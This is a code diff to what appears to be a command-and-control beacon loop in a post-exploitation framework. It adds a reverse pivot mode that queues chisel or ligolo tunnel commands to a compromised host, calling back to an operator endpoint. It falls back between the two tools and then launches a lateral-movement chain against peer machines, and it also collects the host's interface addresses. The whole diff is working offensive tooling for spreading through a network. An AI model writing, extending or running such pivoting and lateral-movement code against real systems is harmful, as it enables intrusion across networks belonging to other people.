@@ -23,6 +23,7 @@ from __future__ import annotations
 import json
 import re
 import shlex
+import socket
 import time
 from collections.abc import Callable
 from dataclasses import dataclass, field
@@ -209,6 +210,8 @@ class BeaconLoopConfig:
             ``apt_lateral_movement`` chain) over beacon-native lateral
             capability commands when a lateral runner is injected.
         pivot_socks_port: Port the beacon SOCKS listener binds for the pivot.
+        pivot_mode: ``reverse`` (beacon dials out through chisel/ligolo) or
+            ``listener`` (beacon binds a SOCKS port, blocked by firewalls).
     """
 
     client_id: str
@@ -220,6 +223,7 @@ class BeaconLoopConfig:
     platform: str = ""
     pivot: bool = True
     pivot_socks_port: int = 1080
+    pivot_mode: str = "reverse"
 
 
 @dataclass
@@ -531,6 +535,15 @@ def _beacon_self_hosts(records: list[dict], client_id: str = "") -> set[str]:
             value = str(payload.get(key, "") or "").strip()
             if beacon_lateral.is_ipv4(value):
                 hosts.add(value)
+    except Exception:
+        pass
+    try:
+        import psutil
+
+        for addresses in psutil.net_if_addrs().values():
+            for address in addresses:
+                if address.family == socket.AF_INET and beacon_lateral.is_ipv4(address.address):
+                    hosts.add(address.address)
     except Exception:
         pass
     return hosts
@@ -982,6 +995,9 @@ def run_beacon_loop(
     queued_all: list[str] = []
     advanced_phases: set[str] = set()
     lateral_started = False
+    pivot_handle = None
+    pivot_attempts = 0
+    pivot_attempt_round = 0
     log(f"[beacon_loop] target={safe_id} goal={config.goal!r} rounds={config.rounds}")
     for round_index in range(1, config.rounds + 1):
         if deadline is not None and time.time() >= deadline:
@@ -1022,25 +1038,74 @@ def run_beacon_loop(
             from modules.loop import beacon_pivot
 
             peers = _selected_peers(records, safe_id)
-            socks_port = beacon_pivot.parse_socks_ready(records)
-            if peers and socks_port is None and not lateral_started:
-                command = beacon_pivot.pivot_command(config.pivot_socks_port)
-                if command not in plan:
-                    plan.append(command)
-            elif peers and socks_port is not None and not lateral_started:
-                lateral_started = True
-                options = {
-                    "pivot_host": beacon_pivot.client_ip(safe_id),
-                    "pivot_port": socks_port,
-                    "sessions_dir": sessions_dir,
-                }
-                log(f"[beacon_loop] pivot ready on {options['pivot_host']}:{socks_port}; running lateral chain")
-                try:
-                    lateral_runner(peers, options)
-                    report.notes.append(f"lateral chain started for {len(peers)} peer(s) via socks:{socks_port}")
-                except Exception as exc:
-                    log(f"[beacon_loop] lateral runner failed: {exc}")
-                    report.notes.append(f"lateral runner failed: {exc}")
+            reverse_used = False
+            if config.pivot_mode == "reverse" and peers and not lateral_started:
+                from modules.loop import reverse_pivot
+
+                if reverse_pivot.available_tools():
+                    reverse_used = True
+                    if pivot_handle is None and pivot_attempts < 2:
+                        tool = "chisel" if pivot_attempts == 0 else "ligolo"
+                        try:
+                            operator_host = _delivery_endpoint(sessions_dir)[0]
+                            pivot_handle = reverse_pivot.start(tool, operator_host)
+                            pivot_attempt_round = round_index
+                            command = pivot_handle.command
+                            if command and command not in queued_all:
+                                if queue_beacon_command(safe_id, command, sessions_dir=sessions_dir):
+                                    queued_all.append(command)
+                                    log(f"[beacon_loop] reverse pivot {tool} command queued")
+                                    report.notes.append(f"reverse pivot {tool} command queued")
+                                else:
+                                    log("[beacon_loop] failed to queue reverse pivot command")
+                        except Exception as exc:
+                            log(f"[beacon_loop] reverse pivot {tool} start failed: {exc}")
+                            report.notes.append(f"reverse pivot {tool} start failed: {exc}")
+                            pivot_handle = None
+                        pivot_attempts += 1
+                    if pivot_handle is not None:
+                        if pivot_handle.ready():
+                            lateral_started = True
+                            chisel = pivot_handle.tool == "chisel"
+                            options = {
+                                "pivot_mode": pivot_handle.tool,
+                                "pivot_host": pivot_handle.socks_host if chisel else "",
+                                "pivot_port": pivot_handle.socks_port if chisel else 0,
+                                "sessions_dir": sessions_dir,
+                            }
+                            log(f"[beacon_loop] pivot {pivot_handle.tool} ready; running lateral chain")
+                            try:
+                                lateral_runner(peers, options)
+                                report.notes.append(
+                                    f"lateral chain started for {len(peers)} peer(s) via {pivot_handle.tool}"
+                                )
+                            except Exception as exc:
+                                log(f"[beacon_loop] lateral runner failed: {exc}")
+                                report.notes.append(f"lateral runner failed: {exc}")
+                        elif round_index - pivot_attempt_round >= 2 and pivot_attempts < 2:
+                            log(f"[beacon_loop] pivot {pivot_handle.tool} not ready; trying fallback")
+                            pivot_handle.cleanup()
+                            pivot_handle = None
+            if not reverse_used:
+                socks_port = beacon_pivot.parse_socks_ready(records)
+                if peers and socks_port is None and not lateral_started:
+                    command = beacon_pivot.pivot_command(config.pivot_socks_port)
+                    if command not in plan:
+                        plan.append(command)
+                elif peers and socks_port is not None and not lateral_started:
+                    lateral_started = True
+                    options = {
+                        "pivot_host": beacon_pivot.client_ip(safe_id),
+                        "pivot_port": socks_port,
+                        "sessions_dir": sessions_dir,
+                    }
+                    log(f"[beacon_loop] pivot ready on {options['pivot_host']}:{socks_port}; running lateral chain")
+                    try:
+                        lateral_runner(peers, options)
+                        report.notes.append(f"lateral chain started for {len(peers)} peer(s) via socks:{socks_port}")
+                    except Exception as exc:
+                        log(f"[beacon_loop] lateral runner failed: {exc}")
+                        report.notes.append(f"lateral runner failed: {exc}")
         else:
             for command in lateral_plan(config.goal, records, sessions_dir=sessions_dir, client_id=safe_id):
                 if command not in plan:
@@ -1067,6 +1132,8 @@ def run_beacon_loop(
         report.rounds_run = round_index
         if round_index < config.rounds:
             sleep(config.round_interval_s)
+    if pivot_handle is not None:
+        pivot_handle.cleanup()
     report.commands_queued = queued_all
     if report.verdict == "aborted":
         report.verdict = "success" if queued_all else "aborted"
